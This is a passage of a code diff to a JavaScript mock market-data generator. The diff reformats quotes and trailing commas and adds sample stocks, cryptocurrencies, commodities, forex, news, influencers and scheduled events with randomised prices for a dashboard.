@@ -4,22 +4,21 @@
 const generateMarketData = () => {
   const now = new Date();
   const timestamps = [];
-  
+
   // Generate timestamps for the last 30 days
   for (let i = 30; i >= 0; i--) {
     const date = new Date(now);
     date.setDate(date.getDate() - i);
     timestamps.push(date.toISOString());
   }
-  
 
   return {
     stocks: [
       {
-        id: 'AAPL',
-        symbol: 'AAPL',
-        name: 'Apple Inc.',
-        sector: 'Technology',
+        id: "AAPL",
+        symbol: "AAPL",
+        name: "Apple Inc.",
+        sector: "Technology",
         currentPrice: 178.45,
         changePercent: 2.34,
         changeAmount: 4.08,
@@ -27,137 +26,137 @@ const generateMarketData = () => {
         marketCap: 2800000000000,
         priceHistory: timestamps.map((ts, idx) => ({
           timestamp: ts,
-          price: 174.50 + Math.random() * 10 - Math.sin(idx / 5) * 5,
-          volume: Math.floor(Math.random() * 10000000) + 40000000
+          price: 174.5 + Math.random() * 10 - Math.sin(idx / 5) * 5,
+          volume: Math.floor(Math.random() * 10000000) + 40000000,
         })),
         alerts: [
           {
-            id: 'alert_aapl_1',
-            type: 'price_threshold',
-            severity: 'high',
-            message: 'AAPL crossed $175 resistance level',
+            id: "alert_aapl_1",
+            type: "price_threshold",
+            severity: "high",
+            message: "AAPL crossed $175 resistance level",
             timestamp: new Date(Date.now() - 3600000).toISOString(),
-            impact: 'positive'
+            impact: "positive",
           },
           {
-            id: 'alert_aapl_2',
-            type: 'volume_surge',
-            severity: 'medium',
-            message: 'Unusual volume spike detected: 125% above average',
+            id: "alert_aapl_2",
+            type: "volume_surge",
+            severity: "medium",
+            message: "Unusual volume spike detected: 125% above average",
             timestamp: new Date(Date.now() - 7200000).toISOString(),
-            impact: 'neutral'
-          }
+            impact: "neutral",
+          },
         ],
         sentiment: {
           overall: 0.72,
           technical: 0.68,
           fundamental: 0.76,
-          social: 0.71
+          social: 0.71,
         },
         keyMetrics: {
           peRatio: 28.5,
           eps: 6.26,
           dividendYield: 0.52,
-          beta: 1.26
-        }
+          beta: 1.26,
+        },
       },
       {
-        id: 'TSLA',
-        symbol: 'TSLA',
-        name: 'Tesla Inc.',
-        sector: 'Automotive',
-        currentPrice: 248.90,
+        id: "TSLA",
+        symbol: "TSLA",
+        name: "Tesla Inc.",
+        sector: "Automotive",
+        currentPrice: 248.9,
         changePercent: -1.23,
-        changeAmount: -3.10,
+        changeAmount: -3.1,
         volume: 98765432,
         marketCap: 790000000000,
         priceHistory: timestamps.map((ts, idx) => ({
           timestamp: ts,
-          price: 252.00 + Math.random() * 15 - Math.cos(idx / 4) * 8,
-          volume: Math.floor(Math.random() * 15000000) + 80000000
+          price: 252.0 + Math.random() * 15 - Math.cos(idx / 4) * 8,
+          volume: Math.floor(Math.random() * 15000000) + 80000000,
         })),
         alerts: [
           {
-            id: 'alert_tsla_1',
-            type: 'news_event',
-            severity: 'high',
-            message: 'Major news: Production update announcement scheduled',
+            id: "alert_tsla_1",
+            type: "news_event",
+            severity: "high",
+            message: "Major news: Production update announcement scheduled",
             timestamp: new Date(Date.now() - 1800000).toISOString(),
-            impact: 'positive'
+            impact: "positive",
           },
           {
-            id: 'alert_tsla_2',
-            type: 'technical_pattern',
-            severity: 'medium',
-            message: 'Bearish divergence detected on RSI indicator',
+            id: "alert_tsla_2",
+            type: "technical_pattern",
+            severity: "medium",
+            message: "Bearish divergence detected on RSI indicator",
             timestamp: new Date(Date.now() - 10800000).toISOString(),
-            impact: 'negative'
-          }
+            impact: "negative",
+          },
         ],
         sentiment: {
           overall: 0.58,
           technical: 0.52,
           fundamental: 0.61,
-          social: 0.60
+          social: 0.6,
         },
         keyMetrics: {
           peRatio: 62.3,
           eps: 3.99,
           dividendYield: 0,
-          beta: 2.15
-        }
+          beta: 2.15,
+        },
       },
       {
-        id: 'NVDA',
-        symbol: 'NVDA',
-        name: 'NVIDIA Corporation',
-        sector: 'Technology',
-        currentPrice: 485.20,
+        id: "NVDA",
+        symbol: "NVDA",
+        name: "NVIDIA Corporation",
+        sector: "Technology",
+        currentPrice: 485.2,
         changePercent: 3.45,
-        changeAmount: 16.20,
+        changeAmount: 16.2,
         volume: 65432109,
         marketCap: 1200000000000,
         priceHistory: timestamps.map((ts, idx) => ({
           timestamp: ts,
-          price: 469.00 + Math.random() * 20 + Math.sin(idx / 3) * 10,
-          volume: Math.floor(Math.random() * 12000000) + 50000000
+          price: 469.0 + Math.random() * 20 + Math.sin(idx / 3) * 10,
+          volume: Math.floor(Math.random() * 12000000) + 50000000,
         })),
         alerts: [
           {
-            id: 'alert_nvda_1',
-            type: 'ai_core_prediction',
-            severity: 'critical',
-            message: 'AI Core: 94% confidence in positive earnings surprise',
+            id: "alert_nvda_1",
+            type: "ai_core_prediction",
+            severity: "critical",
+            message: "AI Core: 94% confidence in positive earnings surprise",
             timestamp: new Date(Date.now() - 5400000).toISOString(),
-            impact: 'positive'
+            impact: "positive",
           },
           {
-            id: 'alert_nvda_2',
-            type: 'insider_activity',
-            severity: 'high',
-            message: 'Multiple insider buys detected in past 48 hours',
+            id: "alert_nvda_2",
+            type: "insider_activity",
+            severity: "high",
+            message: "Multiple insider buys detected in past 48 hours",
             timestamp: new Date(Date.now() - 86400000).toISOString(),
-            impact: 'positive'
-          }
+            impact: "positive",
+          },
         ],
         sentiment: {
           overall: 0.85,
           technical: 0.82,
           fundamental: 0.88,
-          social: 0.84
+          social: 0.84,
         },
         keyMetrics: {
           peRatio: 65.8,
           eps: 7.38,
           dividendYield: 0.03,
-          beta: 1.68
-        }
+          beta: 1.68,
+        },
       },
       {
-        id: 'MSFT',
-        symbol: 'MSFT',
-        name: 'Microsoft Corporation',
-        sector: 'Technology',
+        id: "MSFT",
+        symbol: "MSFT",
+        name: "Microsoft Corporation",
+        sector: "Technology",
         currentPrice: 378.25,
         changePercent: 0.89,
         changeAmount: 3.35,
@@ -165,38 +164,38 @@ const generateMarketData = () => {
         marketCap: 2800000000000,
         priceHistory: timestamps.map((ts, idx) => ({
           timestamp: ts,
-          price: 374.90 + Math.random() * 8 - Math.sin(idx / 6) * 3,
-          volume: Math.floor(Math.random() * 8000000) + 30000000
+          price: 374.9 + Math.random() * 8 - Math.sin(idx / 6) * 3,
+          volume: Math.floor(Math.random() * 8000000) + 30000000,
         })),
         alerts: [
           {
-            id: 'alert_msft_1',
-            type: 'regulatory_news',
-            severity: 'medium',
-            message: 'Regulatory approval for cloud services expansion',
+            id: "alert_msft_1",
+            type: "regulatory_news",
+            severity: "medium",
+            message: "Regulatory approval for cloud services expansion",
             timestamp: new Date(Date.now() - 14400000).toISOString(),
-            impact: 'positive'
-          }
+            impact: "positive",
+          },
         ],
         sentiment: {
-          overall: 0.70,
+          overall: 0.7,
           technical: 0.67,
           fundamental: 0.73,
-          social: 0.69
+          social: 0.69,
         },
         keyMetrics: {
           peRatio: 32.4,
           eps: 11.67,
           dividendYield: 0.73,
-          beta: 0.91
-        }
+          beta: 0.91,
+        },
       },
       {
-        id: 'GOOGL',
-        symbol: 'GOOGL',
-        name: 'Alphabet Inc.',
-        sector: 'Technology',
-        currentPrice: 142.80,
+        id: "GOOGL",
+        symbol: "GOOGL",
+        name: "Alphabet Inc.",
+        sector: "Technology",
+        currentPrice: 142.8,
         changePercent: -0.45,
         changeAmount: -0.65,
         volume: 43210987,
@@ -204,38 +203,115 @@ const generateMarketData = () => {
         priceHistory: timestamps.map((ts, idx) => ({
           timestamp: ts,
           price: 143.45 + Math.random() * 6 - Math.cos(idx / 5) * 4,
-          volume: Math.floor(Math.random() * 10000000) + 35000000
+          volume: Math.floor(Math.random() * 10000000) + 35000000,
         })),
         alerts: [
           {
-            id: 'alert_googl_1',
-            type: 'competitor_news',
-            severity: 'low',
-            message: 'Competitor launched similar AI product',
+            id: "alert_googl_1",
+            type: "competitor_news",
+            severity: "low",
+            message: "Competitor launched similar AI product",
             timestamp: new Date(Date.now() - 21600000).toISOString(),
-            impact: 'negative'
-          }
+            impact: "negative",
+          },
         ],
         sentiment: {
           overall: 0.65,
           technical: 0.63,
           fundamental: 0.67,
-          social: 0.64
+          social: 0.64,
         },
         keyMetrics: {
           peRatio: 24.8,
           eps: 5.76,
           dividendYield: 0,
-          beta: 1.05
-        }
-      }
+          beta: 1.05,
+        },
+      },
+      // Additional stocks
+      {
+        id: "AMZN",
+        symbol: "AMZN",
+        name: "Amazon.com, Inc.",
+        sector: "Consumer Discretionary",
+        currentPrice: 148.35,
+        changePercent: 1.12,
+        changeAmount: 1.65,
+        volume: 30234567,
+        marketCap: 1_500_000_000_000,
+        priceHistory: timestamps.map((ts, idx) => ({
+          timestamp: ts,
+          price: 145 + Math.random() * 8 - Math.sin(idx / 7) * 4,
+          volume: Math.floor(Math.random() * 9000000) + 22000000,
+        })),
+        alerts: [
+          {
+            id: "alert_amzn_1",
+            type: "earnings_surprise",
+            severity: "high",
+            message: "Earnings beat expectations, revenue guidance raised",
+            timestamp: new Date(Date.now() - 8600000).toISOString(),
+            impact: "positive",
+          },
+        ],
+        sentiment: {
+          overall: 0.68,
+          technical: 0.66,
+          fundamental: 0.7,
+          social: 0.65,
+        },
+        keyMetrics: {
+          peRatio: 59.2,
+          eps: 2.5,
+          dividendYield: 0,
+          beta: 1.12,
+        },
+      },
+      {
+        id: "META",
+        symbol: "META",
+        name: "Meta Platforms, Inc.",
+        sector: "Technology",
+        currentPrice: 325.1,
+        changePercent: -0.95,
+        changeAmount: -3.12,
+        volume: 21234567,
+        marketCap: 950000000000,
+        priceHistory: timestamps.map((ts, idx) => ({
+          timestamp: ts,
+          price: 320 + Math.random() * 12 - Math.cos(idx / 6) * 6,
+          volume: Math.floor(Math.random() * 7000000) + 15000000,
+        })),
+        alerts: [
+          {
+            id: "alert_meta_1",
+            type: "ad_revenue",
+            severity: "medium",
+            message: "Ad revenue growth slowing month-over-month",
+            timestamp: new Date(Date.now() - 5400000).toISOString(),
+            impact: "negative",
+          },
+        ],
+        sentiment: {
+          overall: 0.6,
+          technical: 0.58,
+          fundamental: 0.62,
+          social: 0.59,
+        },
+        keyMetrics: {
+          peRatio: 27.5,
+          eps: 11.8,
+          dividendYield: 0,
+          beta: 1.34,
+        },
+      },
     ],
     cryptocurrencies: [
       {
-        id: 'BTC',
-        symbol: 'BTC',
-        name: 'Bitcoin',
-        currentPrice: 43250.50,
+        id: "BTC",
+        symbol: "BTC",
+        name: "Bitcoin",
+        currentPrice: 43250.5,
         changePercent: 1.89,
         changeAmount: 801.25,
         volume: 18500000000,
@@ -243,96 +319,97 @@ const generateMarketData = () => {
         priceHistory: timestamps.map((ts, idx) => ({
           timestamp: ts,
           price: 42449.25 + Math.random() * 2000 - Math.sin(idx / 2) * 800,
-          volume: Math.floor(Math.random() * 5000000000) + 15000000000
+          volume: Math.floor(Math.random() * 5000000000) + 15000000000,
         })),
         alerts: [
           {
-            id: 'alert_btc_1',
-            type: 'ai_core_prediction',
-            severity: 'critical',
-            message: 'AI Core: 91% confidence in bullish breakout pattern',
+            id: "alert_btc_1",
+            type: "ai_core_prediction",
+            severity: "critical",
+            message: "AI Core: 91% confidence in bullish breakout pattern",
             timestamp: new Date(Date.now() - 2700000).toISOString(),
-            impact: 'positive'
+            impact: "positive",
           },
           {
-            id: 'alert_btc_2',
-            type: 'whale_activity',
-            severity: 'high',
-            message: 'Large wallet accumulation: 5,000+ BTC moved to cold storage',
+            id: "alert_btc_2",
+            type: "whale_activity",
+            severity: "high",
+            message:
+              "Large wallet accumulation: 5,000+ BTC moved to cold storage",
             timestamp: new Date(Date.now() - 3600000).toISOString(),
-            impact: 'positive'
+            impact: "positive",
           },
           {
-            id: 'alert_btc_3',
-            type: 'regulatory_news',
-            severity: 'medium',
-            message: 'Regulatory clarity announcement expected this week',
+            id: "alert_btc_3",
+            type: "regulatory_news",
+            severity: "medium",
+            message: "Regulatory clarity announcement expected this week",
             timestamp: new Date(Date.now() - 7200000).toISOString(),
-            impact: 'neutral'
-          }
+            impact: "neutral",
+          },
         ],
         sentiment: {
           overall: 0.78,
           technical: 0.75,
-          fundamental: 0.80,
-          social: 0.79
+          fundamental: 0.8,
+          social: 0.79,
         },
         keyMetrics: {
           circulatingSupply: 19650000,
           maxSupply: 21000000,
           marketDominance: 52.3,
-          hashRate: 450
-        }
+          hashRate: 450,
+        },
       },
       {
-        id: 'ETH',
-        symbol: 'ETH',
-        name: 'Ethereum',
+        id: "ETH",
+        symbol: "ETH",
+        name: "Ethereum",
         currentPrice: 2650.75,
         changePercent: 2.34,
-        changeAmount: 60.50,
+        changeAmount: 60.5,
         volume: 8200000000,
         marketCap: 318000000000,
         priceHistory: timestamps.map((ts, idx) => ({
           timestamp: ts,
           price: 2590.25 + Math.random() * 150 - Math.cos(idx / 2.5) * 60,
-          volume: Math.floor(Math.random() * 2000000000) + 7000000000
+          volume: Math.floor(Math.random() * 2000000000) + 7000000000,
         })),
         alerts: [
           {
-            id: 'alert_eth_1',
-            type: 'network_activity',
-            severity: 'high',
-            message: 'Network upgrade: Gas fees decreased by 40%',
+            id: "alert_eth_1",
+            type: "network_activity",
+            severity: "high",
+            message: "Network upgrade: Gas fees decreased by 40%",
             timestamp: new Date(Date.now() - 4500000).toISOString(),
-            impact: 'positive'
+            impact: "positive",
           },
           {
-            id: 'alert_eth_2',
-            type: 'defi_activity',
-            severity: 'medium',
-            message: 'Total Value Locked (TVL) reached new all-time high',
+            id: "alert_eth_2",
+            type: "defi_activity",
+            severity: "medium",
+            message: "Total Value Locked (TVL) reached new all-time high",
             timestamp: new Date(Date.now() - 9000000).toISOString(),
-            impact: 'positive'
-          }
+            impact: "positive",
+          },
         ],
         sentiment: {
           overall: 0.74,
           technical: 0.71,
           fundamental: 0.77,
-          social: 0.73
+          social: 0.73,
         },
         keyMetrics: {
           circulatingSupply: 120200000,
           maxSupply: null,
           marketDominance: 18.7,
-          gasPrice: 25
-        }
+          gasPrice: 25,
+        },
       },
       {
-        id: 'SOL',
-        symbol: 'SOL',
-        name: 'Solana',
+        id: "SOL",
+        symbol: "SOL",
+        name: "Solana",
         currentPrice: 98.45,
         changePercent: -0.67,
         changeAmount: -0.66,
@@ -341,363 +418,624 @@ const generateMarketData = () => {
         priceHistory: timestamps.map((ts, idx) => ({
           timestamp: ts,
           price: 99.11 + Math.random() * 8 - Math.sin(idx / 3) * 4,
-          volume: Math.floor(Math.random() * 400000000) + 1000000000
+          volume: Math.floor(Math.random() * 400000000) + 1000000000,
         })),
         alerts: [
           {
-            id: 'alert_sol_1',
-            type: 'technical_pattern',
-            severity: 'medium',
-            message: 'Support level holding at $95 - potential reversal signal',
+            id: "alert_sol_1",
+            type: "technical_pattern",
+            severity: "medium",
+            message: "Support level holding at $95 - potential reversal signal",
             timestamp: new Date(Date.now() - 6300000).toISOString(),
-            impact: 'neutral'
-          }
+            impact: "neutral",
+          },
         ],
         sentiment: {
           overall: 0.62,
           technical: 0.59,
           fundamental: 0.65,
-          social: 0.61
+          social: 0.61,
         },
         keyMetrics: {
           circulatingSupply: 457000000,
           maxSupply: null,
           marketDominance: 2.8,
-          transactionsPerSecond: 3000
-        }
-      }
+          transactionsPerSecond: 3000,
+        },
+      },
+      // Additional cryptocurrencies
+      {
+        id: "ADA",
+        symbol: "ADA",
+        name: "Cardano",
+        currentPrice: 0.95,
+        changePercent: 4.12,
+        changeAmount: 0.038,
+        volume: 450000000,
+        marketCap: 32000000000,
+        priceHistory: timestamps.map((ts, idx) => ({
+          timestamp: ts,
+          price: 0.88 + Math.random() * 0.2 + Math.sin(idx / 5) * 0.03,
+          volume: Math.floor(Math.random() * 200000000) + 250000000,
+        })),
+        alerts: [
+          {
+            id: "alert_ada_1",
+            type: "upgrade",
+            severity: "medium",
+            message: "Protocol upgrade scheduled - staking rewards improved",
+            timestamp: new Date(Date.now() - 3600000).toISOString(),
+            impact: "positive",
+          },
+        ],
+        sentiment: {
+          overall: 0.66,
+          technical: 0.63,
+          fundamental: 0.68,
+          social: 0.64,
+        },
+        keyMetrics: {
+          circulatingSupply: 33100000000,
+          maxSupply: 45000000000,
+          marketDominance: 1.2,
+        },
+      },
+      {
+        id: "DOGE",
+        symbol: "DOGE",
+        name: "Dogecoin",
+        currentPrice: 0.18,
+        changePercent: -2.15,
+        changeAmount: -0.004,
+        volume: 1200000000,
+        marketCap: 24000000000,
+        priceHistory: timestamps.map((ts, idx) => ({
+          timestamp: ts,
+          price: 0.175 + Math.random() * 0.02 - Math.cos(idx / 4) * 0.01,
+          volume: Math.floor(Math.random() * 500000000) + 700000000,
+        })),
+        alerts: [],
+        sentiment: {
+          overall: 0.55,
+          technical: 0.5,
+          fundamental: 0.6,
+          social: 0.58,
+        },
+        keyMetrics: {
+          circulatingSupply: 132000000000,
+          maxSupply: null,
+          marketDominance: 0.4,
+        },
+      },
+    ],
+    // Commodities and forex additions
+    commodities: [
+      {
+        id: "GOLD",
+        name: "Gold",
+        symbol: "XAU",
+        currentPrice: 1965.3,
+        changePercent: -0.25,
+        changeAmount: -4.95,
+        timestamp: new Date().toISOString(),
+      },
+      {
+        id: "OIL",
+        name: "Crude Oil (WTI)",
+        symbol: "CL",
+        currentPrice: 74.85,
+        changePercent: 0.8,
+        changeAmount: 0.6,
+        timestamp: new Date().toISOString(),
+      },
+    ],
+    forex: [
+      {
+        pair: "EURUSD",
+        rate: 1.0895,
+        changePercent: -0.12,
+        timestamp: new Date().toISOString(),
+      },
+      {
+        pair: "USDJPY",
+        rate: 133.45,
+        changePercent: 0.2,
+        timestamp: new Date().toISOString(),
+      },
     ],
     news: [
       {
-        id: 'news_1',
-        title: 'Federal Reserve Holds Interest Rates Steady, Signals Potential Cuts',
-        source: 'Financial Times',
-        category: 'macro',
+        id: "news_1",
+        title:
+          "Federal Reserve Holds Interest Rates Steady, Signals Potential Cuts",
+        source: "Financial Times",
+        category: "macro",
         timestamp: new Date(Date.now() - 7200000).toISOString(),
-        impact: 'high',
-        affectedAssets: ['BTC', 'ETH', 'AAPL', 'MSFT'],
-        summary: 'The Federal Reserve announced it will maintain current interest rates while hinting at potential cuts in the coming quarters. This decision has significant implications for both traditional equities and cryptocurrencies.',
+        impact: "high",
+        affectedAssets: ["BTC", "ETH", "AAPL", "MSFT"],
+        summary:
+          "The Federal Reserve announced it will maintain current interest rates while hinting at potential cuts in the coming quarters. This decision has significant implications for both traditional equities and cryptocurrencies.",
         sentiment: 0.65,
-        tags: ['federal-reserve', 'interest-rates', 'macro', 'policy']
+        tags: ["federal-reserve", "interest-rates", "macro", "policy"],
       },
       {
-        id: 'news_2',
-        title: 'NVIDIA Announces Breakthrough in AI Chip Technology',
-        source: 'TechCrunch',
-        category: 'technology',
+        id: "news_2",
+        title: "NVIDIA Announces Breakthrough in AI Chip Technology",
+        source: "TechCrunch",
+        category: "technology",
         timestamp: new Date(Date.now() - 5400000).toISOString(),
-        impact: 'critical',
-        affectedAssets: ['NVDA', 'TSLA'],
-        summary: 'NVIDIA unveiled its next-generation AI chips with 3x performance improvements, triggering significant market movement in tech stocks.',
+        impact: "critical",
+        affectedAssets: ["NVDA", "TSLA"],
+        summary:
+          "NVIDIA unveiled its next-generation AI chips with 3x performance improvements, triggering significant market movement in tech stocks.",
         sentiment: 0.88,
-        tags: ['nvidia', 'ai', 'technology', 'earnings']
+        tags: ["nvidia", "ai", "technology", "earnings"],
       },
       {
-        id: 'news_3',
-        title: 'Bitcoin ETF Sees Record Inflows Despite Market Volatility',
-        source: 'CoinDesk',
-        category: 'crypto',
+        id: "news_3",
+        title: "Bitcoin ETF Sees Record Inflows Despite Market Volatility",
+        source: "CoinDesk",
+        category: "crypto",
         timestamp: new Date(Date.now() - 3600000).toISOString(),
-        impact: 'high',
-        affectedAssets: ['BTC'],
-        summary: 'Institutional investors continue to pour money into Bitcoin ETFs, with net inflows reaching $2.5 billion this week alone.',
+        impact: "high",
+        affectedAssets: ["BTC"],
+        summary:
+          "Institutional investors continue to pour money into Bitcoin ETFs, with net inflows reaching $2.5 billion this week alone.",
         sentiment: 0.82,
-        tags: ['bitcoin', 'etf', 'institutional', 'crypto'],
-        
+        tags: ["bitcoin", "etf", "institutional", "crypto"],
       },
       {
-        id: 'news_4',
-        title: 'Major Exchange Reports Unusual Trading Activity',
-        source: 'Bloomberg',
-        category: 'market',
+        id: "news_4",
+        title: "Major Exchange Reports Unusual Trading Activity",
+        source: "Bloomberg",
+        category: "market",
         timestamp: new Date(Date.now() - 1800000).toISOString(),
-        impact: 'medium',
-        affectedAssets: ['BTC', 'ETH', 'SOL'],
-        summary: 'Cryptocurrency exchange detected and prevented suspicious trading patterns, maintaining market integrity.',
+        impact: "medium",
+        affectedAssets: ["BTC", "ETH", "SOL"],
+        summary:
+          "Cryptocurrency exchange detected and prevented suspicious trading patterns, maintaining market integrity.",
         sentiment: 0.45,
-        tags: ['exchange', 'security', 'trading', 'crypto']
+        tags: ["exchange", "security", "trading", "crypto"],
       },
       {
-        id: 'news_5',
-        title: 'Tesla Reports Strong Q4 Deliveries, Exceeds Expectations',
-        source: 'Reuters',
-        category: 'earnings',
+        id: "news_5",
+        title: "Tesla Reports Strong Q4 Deliveries, Exceeds Expectations",
+        source: "Reuters",
+        category: "earnings",
         timestamp: new Date(Date.now() - 9000000).toISOString(),
-        impact: 'high',
-        affectedAssets: ['TSLA'],
-        summary: 'Tesla delivered 485,000 vehicles in Q4, surpassing analyst estimates and demonstrating strong demand.',
+        impact: "high",
+        affectedAssets: ["TSLA"],
+        summary:
+          "Tesla delivered 485,000 vehicles in Q4, surpassing analyst estimates and demonstrating strong demand.",
         sentiment: 0.79,
-        tags: ['tesla', 'earnings', 'deliveries', 'automotive']
+        tags: ["tesla", "earnings", "deliveries", "automotive"],
       },
       {
-        id: 'news_6',
-        title: 'Apple Faces Antitrust Investigation in EU',
-        source: 'Wall Street Journal',
-        category: 'regulatory',
+        id: "news_6",
+        title: "Apple Faces Antitrust Investigation in EU",
+        source: "Wall Street Journal",
+        category: "regulatory",
         timestamp: new Date(Date.now() - 10800000).toISOString(),
-        impact: 'medium',
-        affectedAssets: ['AAPL'],
-        summary: 'European regulators launch new antitrust probe into Apple\'s App Store practices and payment systems.',
+        impact: "medium",
+        affectedAssets: ["AAPL"],
+        summary:
+          "European regulators launch new antitrust probe into Apple's App Store practices and payment systems.",
         sentiment: 0.42,
-        tags: ['apple', 'antitrust', 'regulatory', 'eu']
+        tags: ["apple", "antitrust", "regulatory", "eu"],
       },
       {
-        id: 'news_7',
-        title: 'Ethereum Layer 2 Solutions See Massive Adoption Surge',
-        source: 'The Block',
-        category: 'crypto',
+        id: "news_7",
+        title: "Ethereum Layer 2 Solutions See Massive Adoption Surge",
+        source: "The Block",
+        category: "crypto",
         timestamp: new Date(Date.now() - 4500000).toISOString(),
-        impact: 'high',
-        affectedAssets: ['ETH'],
-        summary: 'Ethereum Layer 2 networks processed over $50 billion in transactions this month, demonstrating scaling success.',
+        impact: "high",
+        affectedAssets: ["ETH"],
+        summary:
+          "Ethereum Layer 2 networks processed over $50 billion in transactions this month, demonstrating scaling success.",
         sentiment: 0.77,
-        tags: ['ethereum', 'layer2', 'scaling', 'defi']
+        tags: ["ethereum", "layer2", "scaling", "defi"],
       },
       {
-        id: 'news_8',
-        title: 'Microsoft Azure Cloud Revenue Grows 29% Year-Over-Year',
-        source: 'CNBC',
-        category: 'earnings',
+        id: "news_8",
+        title: "Microsoft Azure Cloud Revenue Grows 29% Year-Over-Year",
+        source: "CNBC",
+        category: "earnings",
         timestamp: new Date(Date.now() - 14400000).toISOString(),
-        impact: 'high',
-        affectedAssets: ['MSFT'],
-        summary: 'Microsoft\'s cloud division continues to drive growth with Azure revenue reaching $31.8 billion.',
+        impact: "high",
+        affectedAssets: ["MSFT"],
+        summary:
+          "Microsoft's cloud division continues to drive growth with Azure revenue reaching $31.8 billion.",
         sentiment: 0.73,
-        tags: ['microsoft', 'azure', 'cloud', 'earnings'],
-      }
+        tags: ["microsoft", "azure", "cloud", "earnings"],
+      },
+      // Additional news
+      {
+        id: "news_9",
+        title: "Amazon Announces Expansion of Logistics Network",
+        source: "Reuters",
+        category: "corporate",
+        timestamp: new Date(Date.now() - 3000000).toISOString(),
+        impact: "medium",
+        affectedAssets: ["AMZN"],
+        summary:
+          "Amazon plans to open 12 new fulfillment centers in key U.S. regions to improve delivery times and capacity.",
+        sentiment: 0.68,
+        tags: ["amazon", "logistics", "ecommerce"],
+      },
+      {
+        id: "news_10",
+        title: "Geo-Political Tensions Ease, Oil Prices Fall",
+        source: "AP",
+        category: "commodities",
+        timestamp: new Date(Date.now() - 2000000).toISOString(),
+        impact: "medium",
+        affectedAssets: ["CL", "XAU"],
+        summary:
+          "Diplomatic talks reduced immediate risk premium on crude oil, sending prices lower on the session.",
+        sentiment: 0.52,
+        tags: ["oil", "geopolitics", "commodities"],
+      },
     ],
     influencers: [
       {
-        id: 'inf_1',
-        name: 'Crypto Analyst Pro',
-        handle: '@cryptoanalyst',
-        platform: 'Twitter',
+        id: "inf_1",
+        name: "Crypto Analyst Pro",
+        handle: "@cryptoanalyst",
+        platform: "Twitter",
         followerCount: 1250000,
         credibilityScore: 0.89,
         recentPredictions: [
           {
-            id: 'pred_1',
-            asset: 'BTC',
-            prediction: 'bullish',
+            id: "pred_1",
+            asset: "BTC",
+            prediction: "bullish",
             confidence: 0.92,
             timestamp: new Date(Date.now() - 7200000).toISOString(),
             targetPrice: 45000,
-            timeframe: '30 days'
-          }
+            timeframe: "30 days",
+          },
         ],
-        sentiment: 0.85
+        sentiment: 0.85,
       },
       {
-        id: 'inf_2',
-        name: 'Stock Market Guru',
-        handle: '@stockguru',
-        platform: 'Twitter',
+        id: "inf_2",
+        name: "Stock Market Guru",
+        handle: "@stockguru",
+        platform: "Twitter",
         followerCount: 890000,
         credibilityScore: 0.82,
         recentPredictions: [
           {
-            id: 'pred_2',
-            asset: 'NVDA',
-            prediction: 'bullish',
+            id: "pred_2",
+            asset: "NVDA",
+            prediction: "bullish",
             confidence: 0.88,
             timestamp: new Date(Date.now() - 5400000).toISOString(),
             targetPrice: 520,
-            timeframe: '60 days'
-          }
+            timeframe: "60 days",
+          },
         ],
-        sentiment: 0.78
+        sentiment: 0.78,
       },
       {
-        id: 'inf_3',
-        name: 'Market Insights',
-        handle: '@marketinsights',
-        platform: 'LinkedIn',
+        id: "inf_3",
+        name: "Market Insights",
+        handle: "@marketinsights",
+        platform: "LinkedIn",
         followerCount: 450000,
         credibilityScore: 0.75,
         recentPredictions: [
           {
-            id: 'pred_3',
-            asset: 'TSLA',
-            prediction: 'bearish',
+            id: "pred_3",
+            asset: "TSLA",
+            prediction: "bearish",
             confidence: 0.65,
             timestamp: new Date(Date.now() - 10800000).toISOString(),
             targetPrice: 230,
-            timeframe: '45 days'
-          }
+            timeframe: "45 days",
+          },
         ],
-        sentiment: 0.55
-      }
+        sentiment: 0.55,
+      },
+      // Additional influencers
+      {
+        id: "inf_4",
+        name: "Tech Whisperer",
+        handle: "@techwhisperer",
+        platform: "Twitter",
+        followerCount: 560000,
+        credibilityScore: 0.8,
+        recentPredictions: [
+          {
+            id: "pred_4",
+            asset: "AMZN",
+            prediction: "bullish",
+            confidence: 0.76,
+            timestamp: new Date(Date.now() - 3600000).toISOString(),
+            targetPrice: 165,
+            timeframe: "90 days",
+          },
+        ],
+        sentiment: 0.72,
+      },
     ],
     marketEvents: [
       {
-        id: 'event_1',
-        type: 'earnings_release',
-        asset: 'NVDA',
+        id: "event_1",
+        type: "earnings_release",
+        asset: "NVDA",
         scheduledTime: new Date(Date.now() + 86400000 * 5).toISOString(),
-        importance: 'critical',
-        expectedImpact: 'positive',
-        description: 'NVIDIA Q4 2024 Earnings Report',
+        importance: "critical",
+        expectedImpact: "positive",
+        description: "NVIDIA Q4 2024 Earnings Report",
         aiCorePrediction: {
           confidence: 0.94,
-          predictedMove: 'upside',
-          magnitude: 'high'
-        }
+          predictedMove: "upside",
+          magnitude: "high",
+        },
       },
       {
-        id: 'event_2',
-        type: 'economic_indicator',
-        asset: 'market_wide',
+        id: "event_2",
+        type: "economic_indicator",
+        asset: "market_wide",
         scheduledTime: new Date(Date.now() + 86400000 * 3).toISOString(),
-        importance: 'high',
-        expectedImpact: 'neutral',
-        description: 'US Non-Farm Payrolls Report',
+        importance: "high",
+        expectedImpact: "neutral",
+        description: "US Non-Farm Payrolls Report",
         aiCorePrediction: {
           confidence: 0.87,
-          predictedMove: 'moderate',
-          magnitude: 'medium'
-        }
+          predictedMove: "moderate",
+          magnitude: "medium",
+        },
       },
       {
-        id: 'event_3',
-        type: 'product_launch',
-        asset: 'AAPL',
+        id: "event_3",
+        type: "product_launch",
+        asset: "AAPL",
         scheduledTime: new Date(Date.now() + 86400000 * 7).toISOString(),
-        importance: 'high',
-        expectedImpact: 'positive',
-        description: 'Apple Vision Pro Public Launch',
+        importance: "high",
+        expectedImpact: "positive",
+        description: "Apple Vision Pro Public Launch",
         aiCorePrediction: {
           confidence: 0.91,
-          predictedMove: 'upside',
-          magnitude: 'medium'
-        }
+          predictedMove: "upside",
+          magnitude: "medium",
+        },
       },
       {
-        id: 'event_4',
-        type: 'network_upgrade',
-        asset: 'ETH',
+        id: "event_4",
+        type: "network_upgrade",
+        asset: "ETH",
         scheduledTime: new Date(Date.now() + 86400000 * 14).toISOString(),
-        importance: 'high',
-        expectedImpact: 'positive',
-        description: 'Ethereum Protocol Upgrade - EIP-4844',
+        importance: "high",
+        expectedImpact: "positive",
+        description: "Ethereum Protocol Upgrade - EIP-4844",
         aiCorePrediction: {
           confidence: 0.89,
-          predictedMove: 'upside',
-          magnitude: 'high'
-        }
-      }
+          predictedMove: "upside",
+          magnitude: "high",
+        },
+      },
+      // Additional events
+      {
+        id: "event_5",
+        type: "ipo",
+        asset: "newco",
